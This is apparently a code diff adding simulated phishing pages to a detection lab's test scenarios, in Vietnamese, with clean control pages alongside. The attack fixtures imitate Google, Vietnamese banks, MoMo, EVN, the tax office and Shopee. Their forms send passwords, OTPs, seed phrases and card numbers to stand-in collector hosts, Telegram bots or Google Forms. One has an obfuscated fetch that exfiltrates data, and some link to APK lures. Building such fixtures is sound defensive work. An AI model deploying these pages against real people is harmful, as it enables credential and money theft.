@@ -378,6 +378,176 @@ SCENARIOS: dict[str, LabScenario] = {
 </body>
 </html>""",
     ),
+    # === 14 KỊCH BẢN MỞ RỘNG PHÒNG LAB 20 KỊCH BẢN (CẤP 91: 16 TẤN CÔNG + 4 ĐỐI CHỨNG SẠCH = 20) ===
+    "bitb_google_fake_popup": LabScenario(
+        id="bitb_google_fake_popup",
+        title="Lab 7: Tấn công BitB — Cửa sổ Đăng nhập Google Giả Vẽ Trong Trang (Cấp 24)",
+        short_label="Lab 7: BitB Cửa sổ giả Google",
+        virtual_url="https://login-sso-portal-demo.invalid/google-auth",
+        expected_verdict="dangerous",
+        description="Vẽ thanh địa chỉ ổ khóa https://accounts.google.com giả bằng HTML/CSS (Browser-in-the-Browser) để đánh cắp mật khẩu Gmail.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Đăng nhập Google — Mô phỏng BitB</title></head>
+<body><div class="window-chrome"><div class="title-bar"><span>https://accounts.google.com/signin/v2/identifier</span><button>×</button></div>
+<form action="https://steal-bitb-demo.invalid/collect" method="POST"><h2>Sign in with Google</h2>
+<input name="email" type="email" /><input name="password" type="password" /><button type="submit">Next</button></form></div></body></html>""",
+    ),
+    "web3_seed_drainer_kit": LabScenario(
+        id="web3_seed_drainer_kit",
+        title="Lab 8: Mã độc Rút ví Tiền số Web3 setApprovalForAll & Đòi 12 từ Seed Phrase (Cấp 25)",
+        short_label="Lab 8: Web3 Drainer & Seed Phrase",
+        virtual_url="https://airdrop-usdt-claim-demo.invalid/connect",
+        expected_verdict="dangerous",
+        description="Gọi lệnh ethereum.request('eth_sign') + setApprovalForAll và dựng biểu mẫu đòi 12 từ khôi phục ví (Seed Phrase).",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Claim Airdrop — Mô phỏng Web3 Drainer</title></head>
+<body><h2>Nhận Airdrop USDT — Nhập 12 từ khôi phục ví (Seed Phrase)</h2>
+<form action="https://drainer-demo.invalid/seed" method="POST"><input name="seed_phrase" placeholder="12 word recovery phrase" /><button>Claim</button></form>
+<script>async function drain(){ await window.ethereum.request({method:'eth_sign'}); var fn='setApprovalForAll'; }</script></body></html>""",
+    ),
+    "free_hosting_vcb_sites": LabScenario(
+        id="free_hosting_vcb_sites",
+        title="Lab 9: Lừa đảo Ký sinh Google Sites Giả Vietcombank Đòi OTP (Cấp 17)",
+        short_label="Lab 9: Ký sinh Google Sites → VCB",
+        virtual_url="https://sites.google.com/view/vietcombank-xacthuc-otp",
+        expected_verdict="dangerous",
+        description="Trang giả mạo Vietcombank lợi dụng tên miền công cộng sites.google.com để lách danh sách trắng google.com.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Vietcombank Xác thực Sinh trắc học</title></head>
+<body><h2>Vietcombank Digibank — Xác thực SmartOTP khẩn cấp</h2>
+<form action="https://api.telegram.org/bot000000:DEMO_TOKEN/sendMessage" method="POST">
+<input name="phone" /><input name="password" type="password" /><input name="otp" /><button>Xác nhận</button></form></body></html>""",
+    ),
+    "bidv_subdomain_spoof": LabScenario(
+        id="bidv_subdomain_spoof",
+        title="Lab 10: Giả mạo Tên miền Phụ (Subdomain Spoofing) BIDV SmartBanking",
+        short_label="Lab 10: Subdomain Spoof BIDV",
+        virtual_url="https://bidv.com.vn.xacthuc-baomat-demo.invalid/login",
+        expected_verdict="dangerous",
+        description="Đặt 'bidv.com.vn' làm subdomain đánh lừa mắt nhìn trong khi tên miền gốc là xacthuc-baomat-demo.invalid.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>BIDV SmartBanking — Mô phỏng</title></head>
+<body><h2>BIDV SmartBanking — Mở khóa tài khoản</h2><form action="https://evil-bidv.invalid/steal" method="POST">
+<input name="user" /><input name="password" type="password" /><input name="otp" /><button>Đăng nhập</button></form></body></html>""",
+    ),
+    "techcombank_homoglyph_otp": LabScenario(
+        id="techcombank_homoglyph_otp",
+        title="Lab 11: Giả mạo Ký tự Tương tự (Homoglyph) Techcombank",
+        short_label="Lab 11: Homoglyph Techcombank",
+        virtual_url="https://t3chc0mbank-sinhtrachoc.xyz/verify",
+        expected_verdict="dangerous",
+        description="Thay ký tự e→3, o→0 (t3chc0mbank) kết hợp đuôi .xyz rủi ro cao và biểu mẫu đòi mật khẩu + OTP.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Techcombank Mobile</title></head>
+<body><h2>Cập nhật sinh trắc học Techcombank</h2><form action="https://tcb-collector.invalid/otp" method="POST">
+<input name="password" type="password" /><input name="otp" /><button>Gửi</button></form></body></html>""",
+    ),
+    "evn_countdown_darkpattern": LabScenario(
+        id="evn_countdown_darkpattern",
+        title="Lab 12: Giả Điện lực EVN Dọa Cắt điện + Bẫy Đếm ngược & Ép tải APK (Cấp 26)",
+        short_label="Lab 12: Giả EVN + Đếm ngược + APK",
+        virtual_url="https://evn-thanhtoan-tiendien.top/hoadon",
+        expected_verdict="dangerous",
+        description="Tạo đồng hồ đếm ngược dọa cắt điện trong 2 giờ kèm nút tải EVN_CSKH.apk.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Thông báo Cắt điện EVN Khẩn</title></head>
+<body><h2>Tài khoản điện lực sẽ bị cắt sau 01:59:59!</h2><p>Chỉ còn 5 phút để thanh toán hóa đơn.</p>
+<a href="https://evn-thanhtoan-tiendien.top/EVN_CSKH.apk">Tải ứng dụng EVN.apk ngay</a></body></html>""",
+    ),
+    "tax_etax_apk_lure": LabScenario(
+        id="tax_etax_apk_lure",
+        title="Lab 13: Giả mạo Tổng cục Thuế Hoàn thuế TNCN + Tải eTax.apk",
+        short_label="Lab 13: Giả Tổng cục Thuế eTax",
+        virtual_url="https://gdt.gov.vn.hoanthue-tncn.click/etax",
+        expected_verdict="dangerous",
+        description="Nhái subdomain gdt.gov.vn dụ tải file eTax_Mobile.apk và nhập số thẻ ngân hàng nhận tiền hoàn thuế.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Tổng cục Thuế — Hoàn thuế TNCN</title></head>
+<body><h2>Nhận tiền hoàn thuế TNCN 2026</h2><a href="https://gdt.gov.vn.hoanthue-tncn.click/eTax_Mobile.apk">Tải eTax.apk</a>
+<form action="https://tax-steal.invalid/card" method="POST"><input name="card_number" /><input name="cvv" /><input name="otp" /></form></body></html>""",
+    ),
+    "google_forms_credential_lure": LabScenario(
+        id="google_forms_credential_lure",
+        title="Lab 14: Biểu mẫu Thu thập Mật khẩu & OTP Tuồn Về Google Forms (Cấp 27)",
+        short_label="Lab 14: Form Mật khẩu → Google Forms",
+        virtual_url="https://mbbank-nanghanmuc-the.online/form",
+        expected_verdict="dangerous",
+        description="Trang giả MB Bank chĩa thuộc tính action của form mật khẩu/OTP thẳng về docs.google.com/forms.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>MB Bank Nâng hạn mức</title></head>
+<body><h2>MB Bank — Xác nhận nâng hạn mức thẻ tín dụng</h2>
+<form action="https://docs.google.com/forms/d/e/1FAIpQLDemo/formResponse" method="POST">
+<input name="password" type="password" /><input name="otp" /><button>Xác nhận</button></form></body></html>""",
+    ),
+    "fake_shopee_flashsale_clone": LabScenario(
+        id="fake_shopee_flashsale_clone",
+        title="Lab 15: Giả mạo Sàn TMĐT Shopee Flash Sale Giảm 95% (Cấp 46 Shop Trust)",
+        short_label="Lab 15: Giả Shopee Giảm 95%",
+        virtual_url="https://shopee-khuyenmai-95.web.app/flash-sale",
+        expected_verdict="dangerous",
+        description="Ký sinh Firebase web.app giả sàn Shopee giảm giá ảo 95% kèm đếm ngược và thu thông tin thẻ.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Shopee Flash Sale Giảm 95%</title></head>
+<body><h2>Shopee Siêu Sale Giảm tới 95% — Mua ngay trong 04:59!</h2><p>Thêm vào giỏ hàng thanh toán ngay.</p>
+<form action="https://shopee-steal.invalid/pay" method="POST"><input name="card_number" /><input name="otp" /></form></body></html>""",
+    ),
+    "momo_lucky_voucher_phish": LabScenario(
+        id="momo_lucky_voucher_phish",
+        title="Lab 16: Giả Ví MoMo Trúng Voucher Tri ân 5 Triệu Đòi Mật khẩu & OTP",
+        short_label="Lab 16: Giả MoMo Trúng thưởng",
+        virtual_url="https://m0mo-nhanthuong-trien.vip/gift",
+        expected_verdict="dangerous",
+        description="Giả mạo MoMo bằng homoglyph m0mo kết hợp bẫy trúng thưởng voucher đòi mật khẩu ví & OTP.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>MoMo Quà Tri Ân</title></head>
+<body><h2>Chúc mừng bạn trúng thưởng 5.000.000đ Ví MoMo!</h2>
+<form action="https://momo-steal.invalid/login" method="POST"><input name="phone" /><input name="password" type="password" /><input name="otp" /></form></body></html>""",
+    ),
+    "js_5layer_obfuscated_stealer": LabScenario(
+        id="js_5layer_obfuscated_stealer",
+        title="Lab 17: Mã độc JS Làm rối Đa tầng Hex + String.fromCharCode (Cấp 21–22)",
+        short_label="Lab 17: JS Làm rối Đa tầng",
+        virtual_url="https://agribank-baomat-taikhoan.icu/auth",
+        expected_verdict="dangerous",
+        description="Sử dụng ghép chuỗi động window['fe'+'tch'] và mã hóa String.fromCharCode giấu Telegram Bot URL.",
+        probe_wait_ms=800,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Agribank E-Mobile</title></head>
+<body><h2>Xác thực Agribank</h2><form action="https://agri-steal.invalid/post" method="POST"><input name="password" type="password" /><input name="otp" /></form>
+<script>var u = "https://api.tele" + "gram.org/bot99999:DEMO/sendMessage"; window["fe"+"tch"](u, {method:"POST"});</script></body></html>""",
+    ),
+    "clean_university_library": LabScenario(
+        id="clean_university_library",
+        title="Lab 18: Thư viện Điện tử Đại học Sạch (Đối chứng 2/4 — 0% Báo nhầm)",
+        short_label="Lab 18: Thư viện .edu.vn Sạch",
+        virtual_url="https://thuvien-demo.hust.edu.vn/sach-khoa-hoc",
+        expected_verdict="safe",
+        description="Trang thư viện tài liệu học tập đuôi .edu.vn sạch, chỉ có danh mục sách và tìm kiếm GET.",
+        probe_wait_ms=700,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>Thư viện Khoa học — Đối chứng Sạch</title></head>
+<body><h1>Thư viện Số Tài liệu STEM &amp; Tin học</h1><p>Tra cứu sách giáo khoa, bài giảng và tài liệu ôn thi THPT Quốc gia miễn phí.</p></body></html>""",
+    ),
+    "clean_student_github_blog": LabScenario(
+        id="clean_student_github_blog",
+        title="Lab 19: Blog Dự án Học sinh Trên GitHub Pages (Đối chứng 3/4 — 0% Báo nhầm)",
+        short_label="Lab 19: Blog STEM GitHub.io Sạch",
+        virtual_url="https://clb-tin-hoc-11a1.github.io/bai-viet/python",
+        expected_verdict="safe",
+        description="Trang blog chia sẻ kiến thức lập trình Python của học sinh trên github.io — kiểm chứng không báo nhầm dự án sạch!",
+        probe_wait_ms=700,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>CLB Tin học 11A1 — Blog Học lập trình</title></head>
+<body><h1>Học Python cơ bản cho học sinh THPT</h1><p>Hướng dẫn viết vòng lặp, hàm và dự án khoa học kỹ thuật.</p></body></html>""",
+    ),
+    "clean_vn_science_news": LabScenario(
+        id="clean_vn_science_news",
+        title="Lab 20: Trang Tin tức Khoa học Giáo dục Việt Nam (Đối chứng 4/4 — 0% Báo nhầm)",
+        short_label="Lab 20: Tin Khoa học .vn Sạch",
+        virtual_url="https://khoahoc-giaoduc-demo.vn/bai-viet/an-toan-mang-hoc-duong",
+        expected_verdict="safe",
+        description="Bài viết tuyên truyền an toàn không gian mạng cho học sinh THPT trên tên miền .vn sạch, không có biểu mẫu nhạy cảm.",
+        probe_wait_ms=700,
+        html_content="""<!DOCTYPE html><html lang="vi"><head><meta charset="UTF-8"><title>An toàn Mạng Học đường 2027</title></head>
+<body><h1>5 Thói quen An toàn Internet cho Học sinh</h1><p>Luôn kiểm tra kỹ tên miền gốc trước khi bấm liên kết lạ và không chia sẻ mã OTP.</p></body></html>""",
+    ),
 }
 
 
